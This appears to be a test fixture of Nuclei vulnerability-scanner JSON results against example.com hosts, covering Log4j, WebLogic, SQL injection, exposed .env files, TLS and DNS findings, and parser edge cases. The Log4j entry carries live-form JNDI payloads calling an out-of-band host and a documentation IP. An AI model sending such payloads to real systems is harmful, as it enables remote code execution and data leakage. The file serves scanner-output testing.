@@ -1,0 +1,286 @@
+[
+  {
+    "template": "http/cves/2021/CVE-2021-44228.yaml",
+    "template-url": "https://github.com/projectdiscovery/nuclei-templates/blob/main/http/cves/2021/CVE-2021-44228.yaml",
+    "template-id": "CVE-2021-44228",
+    "template-path": "nuclei-templates/http/cves/2021/CVE-2021-44228.yaml",
+    "info": {
+      "name": "Apache Log4j2 Remote Code Injection",
+      "author": ["pdteam"],
+      "tags": "cve,cve2021,rce,log4j",
+      "reference": [
+        "https://logging.apache.org/log4j/2.x/security.html",
+        "https://www.cisa.gov/uscert/apache-log4j-vulnerability-guidance"
+      ],
+      "severity": "critical",
+      "description": "Apache Log4j2 is vulnerable to remote code execution through crafted JNDI lookup strings.",
+      "impact": "An unauthenticated attacker can execute arbitrary code on the affected system.",
+      "remediation": "Upgrade Apache Log4j2 to a supported fixed version and remove the vulnerable artifacts.",
+      "classification": {
+        "cve-id": ["cve-2021-44228"],
+        "cwe-id": ["CWE-502", "CWE-400"],
+        "cvss-metrics": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H",
+        "cvss-score": 10,
+        "epss-score": 0.97
+      }
+    },
+    "type": "http",
+    "host": "https://app.example.com:8443",
+    "port": "8443",
+    "scheme": "https",
+    "url": "https://app.example.com:8443/api/login",
+    "matched-at": "https://app.example.com:8443/api/login?x=${jndi:ldap://${hostName}.uri.c0abc123.oast.fun/a}",
+    "request": "GET /api/login HTTP/1.1\nHost: app.example.com:8443",
+    "response": "HTTP/1.1 200 OK\nX-Issue: ${jndi:ldap://203.0.113.10/a}",
+    "ip": "203.0.113.10",
+    "timestamp": "2026-12-19T08:00:00Z",
+    "curl-command": "curl -X 'GET' 'https://app.example.com:8443/api/login'",
+    "matcher-status": true,
+    "extracted-results": ["203.0.113.10", "app"]
+  },
+  {
+    "template": "http/technologies/tech-detect.yaml",
+    "template-url": "https://github.com/projectdiscovery/nuclei-templates/blob/main/http/technologies/tech-detect.yaml",
+    "template-id": "tech-detect",
+    "template-path": "nuclei-templates/http/technologies/tech-detect.yaml",
+    "info": {
+      "name": "Wappalyzer Technology Detection",
+      "author": ["pdteam"],
+      "tags": "tech,wappalyzer",
+      "severity": "info"
+    },
+    "type": "http",
+    "host": "https://app.example.com:8443",
+    "port": "8443",
+    "scheme": "https",
+    "url": "https://app.example.com:8443",
+    "matched-at": "https://app.example.com:8443",
+    "curl-command": "curl -X 'GET' 'https://app.example.com:8443'",
+    "matcher-status": true,
+    "matcher-name": "nginx"
+  },
+  {
+    "template": "http/technologies/tech-detect.yaml",
+    "template-url": "https://github.com/projectdiscovery/nuclei-templates/blob/main/http/technologies/tech-detect.yaml",
+    "template-id": "tech-detect",
+    "template-path": "nuclei-templates/http/technologies/tech-detect.yaml",
+    "info": {
+      "name": "Wappalyzer Technology Detection",
+      "author": ["pdteam"],
+      "tags": "tech,wappalyzer",
+      "severity": "info"
+    },
+    "type": "http",
+    "host": "https://app.example.com:8443",
+    "port": "8443",
+    "scheme": "https",
+    "url": "https://app.example.com:8443",
+    "matched-at": "https://app.example.com:8443",
+    "curl-command": "curl -X 'GET' 'https://app.example.com:8443'",
+    "matcher-status": true,
+    "matcher-name": "php"
+  },
+  {
+    "template": "dns/saas-service-detection.yaml",
+    "template-url": "https://github.com/projectdiscovery/nuclei-templates/blob/main/dns/saas-service-detection.yaml",
+    "template-id": "dns-saas-service-detection",
+    "template-path": "nuclei-templates/dns/saas-service-detection.yaml",
+    "info": {
+      "name": "SaaS Service Detection",
+      "author": ["pdteam"],
+      "tags": "dns,saas",
+      "reference": ["https://www.example.com/saas"],
+      "severity": "info"
+    },
+    "type": "dns",
+    "host": "app.example.com.",
+    "matched-at": "app.example.com",
+    "timestamp": "2026-12-19T08:01:00Z",
+    "matcher-status": true,
+    "extracted-results": ["app.example.net."]
+  },
+  {
+    "template": "ssl/weak-cipher-suites.yaml",
+    "template-url": "https://github.com/projectdiscovery/nuclei-templates/blob/main/ssl/weak-cipher-suites.yaml",
+    "template-id": "weak-cipher-suites",
+    "template-path": "nuclei-templates/ssl/weak-cipher-suites.yaml",
+    "info": {
+      "name": "Weak Cipher Suites Detection",
+      "author": ["pdteam"],
+      "tags": "ssl,tls",
+      "reference": "https://www.example.com/tls",
+      "severity": "low",
+      "classification": {"cwe-id": "CWE-326"}
+    },
+    "type": "ssl",
+    "host": "app.example.com",
+    "port": "443",
+    "matched-at": "app.example.com:443",
+    "timestamp": "2026-12-19T08:02:00Z",
+    "matcher-status": true,
+    "extractor-name": "tls-1.0"
+  },
+  {
+    "template": "http/cves/same-name-first.yaml",
+    "template-id": "CVE-2019-2725",
+    "info": {
+      "name": "Oracle WebLogic Server - Remote Command Execution",
+      "severity": "high",
+      "classification": {"cve-id": "CVE-2019-2725"}
+    },
+    "type": "http",
+    "matched-at": "https://same-name.example.com/find",
+    "matcher-status": true
+  },
+  {
+    "template": "http/cves/same-name-second.yaml",
+    "template-id": "CVE-2019-2729",
+    "info": {
+      "name": "Oracle WebLogic Server - Remote Command Execution",
+      "severity": "high",
+      "classification": {"cve-id": "CVE-2019-2729"}
+    },
+    "type": "http",
+    "matched-at": "https://same-name.example.com/find",
+    "matcher-status": true
+  },
+  {
+    "template": "http/paths/random-query.yaml",
+    "template-id": "random-query",
+    "info": {"name": "Random Query", "severity": "low"},
+    "type": "http",
+    "matched-at": "https://query.example.com/detect?b=2&a=1",
+    "matcher-status": true
+  },
+  {
+    "template": "http/paths/random-query.yaml",
+    "template-id": "random-query",
+    "info": {"name": "Random Query", "severity": "low"},
+    "type": "http",
+    "matched-at": "https://query.example.com/detect?a=3&b=4",
+    "matcher-status": true
+  },
+  {
+    "template": "http/exposures/configs/exposed-env-file.yaml",
+    "template-url": "https://github.com/projectdiscovery/nuclei-templates/blob/main/",
+    "template-id": "exposed-env-file",
+    "template-path": "nuclei-templates/http/exposures/configs/exposed-env-file.yaml",
+    "info": {
+      "name": "Exposed Environment File",
+      "author": ["pdteam"],
+      "tags": "exposure,config",
+      "severity": "medium",
+      "classification": {
+        "cvss-metrics": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N",
+        "cwe-id": "CWE-200,CWE-538"
+      }
+    },
+    "type": "http",
+    "host": "https://app.example.com:8443",
+    "port": "8443",
+    "scheme": "https",
+    "url": "https://app.example.com:8443/.env",
+    "matched-at": "https://app.example.com:8443/.env",
+    "timestamp": "2026-12-19T08:03:00Z",
+    "matcher-status": true
+  },
+  {
+    "template": "http/exposures/configs/exposed-env-file.yaml",
+    "template-url": "https://github.com/projectdiscovery/nuclei-templates/blob/main/",
+    "template-id": "exposed-env-file",
+    "template-path": "nuclei-templates/http/exposures/configs/exposed-env-file.yaml",
+    "info": {
+      "name": "Exposed Environment File",
+      "author": ["pdteam"],
+      "tags": "exposure,config",
+      "severity": "medium",
+      "classification": {
+        "cvss-metrics": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N",
+        "cwe-id": "CWE-200,CWE-538"
+      }
+    },
+    "type": "http",
+    "host": "https://app.example.com:8443",
+    "port": "8443",
+    "scheme": "https",
+    "url": "https://app.example.com:8443/backup/.env",
+    "matched-at": "https://app.example.com:8443/backup/.env",
+    "timestamp": "2026-12-19T08:04:00Z",
+    "matcher-status": false
+  },
+  {
+    "template": "dns/ipv6-detection.yaml",
+    "template-id": "ipv6-detection",
+    "info": {"name": "IPv6 Address Detected", "author": ["pdteam"], "severity": "info"},
+    "type": "dns",
+    "matched-at": "2001:db8::1",
+    "matcher-status": true
+  },
+  {
+    "template": "dns/ipv6-detection.yaml",
+    "template-id": "ipv6-detection",
+    "info": {"name": "IPv6 Address Detected", "author": ["pdteam"], "severity": "info"},
+    "type": "dns",
+    "matched-at": "2001:db8::2",
+    "matcher-status": true
+  },
+  {
+    "template": "file/config-secret.yaml",
+    "template-id": "config-secret",
+    "info": {"name": "Config Secret", "author": ["pdteam"], "severity": "high"},
+    "type": "file",
+    "matched-at": "src/config.js",
+    "matched-line": [12],
+    "matcher-status": true
+  },
+  {
+    "template": "ssl/tls-version.yaml",
+    "template-id": "tls-version",
+    "info": {"name": "TLS Version", "author": ["pdteam"], "severity": "low", "reference": ["https://tls.example/"]},
+    "type": "ssl",
+    "host": "app.example.com",
+    "matched-at": "app.example.com",
+    "extracted-results": ["TLSv1.2"],
+    "matcher-status": true
+  },
+  {
+    "template": "ssl/tls-version.yaml",
+    "template-id": "tls-version",
+    "info": {"name": "TLS Version", "author": ["pdteam"], "severity": "low", "reference": ["https://tls.example/1.2", "https://tls.example/", "https://tls.example/1.1"]},
+    "type": "ssl",
+    "host": "app.example.com",
+    "matched-at": "app.example.com",
+    "extracted-results": ["TLSv1.1"],
+    "matcher-status": true
+  },
+  {
+    "template": "http/fuzzing/error-based-sql-injection.yaml",
+    "template-id": "error-based-sql-injection",
+    "info": {"name": "SQL Injection", "author": ["pdteam"], "severity": "critical"},
+    "type": "http",
+    "matched-at": "https://app.example.com/api/items",
+    "fuzzing_parameter": "id",
+    "matcher-status": true
+  },
+  {
+    "template": "http/misconfiguration/empty-name.yaml",
+    "template-id": "empty-name",
+    "info": {"name": "", "author": ["pdteam"], "severity": "medium"},
+    "type": "http",
+    "matched-at": "https://app.example.com/empty",
+    "matcher-status": true
+  },
+  {
+    "template": "http/cves/multiple.yaml",
+    "template-id": "multiple-cves",
+    "info": {
+      "name": "Multiple CVEs",
+      "author": ["pdteam"],
+      "severity": "high",
+      "classification": {"cve-id": ["CVE-2024-0001", "cve-2024-0002", "CVE-2024-0002"]}
+    },
+    "type": "http",
+    "matched-at": "https://app.example.com/multiple",
+    "matcher-status": true
+  }
+]
